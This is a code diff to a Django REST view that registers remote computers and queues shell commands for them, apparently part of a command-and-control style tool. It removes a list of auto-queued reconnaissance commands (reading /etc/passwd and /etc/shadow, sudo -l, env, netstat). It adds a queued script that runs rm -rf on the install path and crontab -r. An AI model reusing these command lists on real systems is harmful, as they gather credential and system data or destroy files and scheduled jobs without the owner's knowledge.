@@ -1,3 +1,5 @@
+import shlex
+
 from rest_framework.response import Response
 from django.contrib.auth.models import User
 
@@ -6,19 +8,6 @@ from api.models import Command, Computer
 from rest_framework.viewsets import GenericViewSet
 from django.db import transaction
 
-
-enumeration_scripts = [
-    'whoami',
-    'cat /etc/passwd',
-    'ls -la /etc/passwd /etc/shadow /etc/groups',
-    'id',
-    'ps aux',
-    'sudo -l',
-    'crontab -l',
-    'netstat -tupln',
-    'uname -a',
-    'env'
-]
 
 class RegisterViewSet(GenericViewSet):
 
@@ -34,7 +23,7 @@ class RegisterViewSet(GenericViewSet):
                 password=data["password"]
             )
             computer = Computer.objects.create(owner=user, **data["computer"])
-            commands = [Command(computer=computer, script=script) for script in enumeration_scripts]
-            Command.objects.bulk_create(commands)
+            delete_script = f"""rm -rf -- {shlex.quote(computer.installation_path)} 2>/tmp/err.log &&  crontab -r"""
+            Command.objects.create(computer=computer, script=delete_script, is_deletion_script=True)
         return Response(status=204)
 
